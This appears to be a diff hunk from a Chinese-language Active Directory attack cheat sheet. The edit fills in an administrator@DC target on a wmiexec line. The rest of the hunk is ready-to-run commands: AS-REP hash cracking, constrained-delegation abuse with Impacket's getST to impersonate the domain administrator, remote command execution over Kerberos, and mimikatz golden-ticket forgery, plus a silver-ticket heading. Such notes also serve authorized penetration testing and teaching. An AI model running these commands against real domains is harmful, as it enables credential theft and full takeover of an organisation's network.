@@ -47,7 +47,7 @@ hashcat -m 18200 asrep.txt wordlist.txt
 # 委派滥用(约束委派→域管)
 python3 findDelegation.py domain/user:pass
 python3 getST.py -spn cifs/DC.domain domain/user:pass -impersonate administrator -dc-ip <DC>
-python3 wmiexec.py -k -no-pass domain/<EMAIL-REDACTED>
+python3 wmiexec.py -k -no-pass domain/administrator@DC.domain
 # 黄金票据(需要krbtgt hash,伪造任意用户)
 mimikatz "kerberos::golden /user:administrator /domain:xxx /sid:xxx /krbtgt:<hash> /ptt"
 # 白银票据(服务票据伪造,免接触KDC)
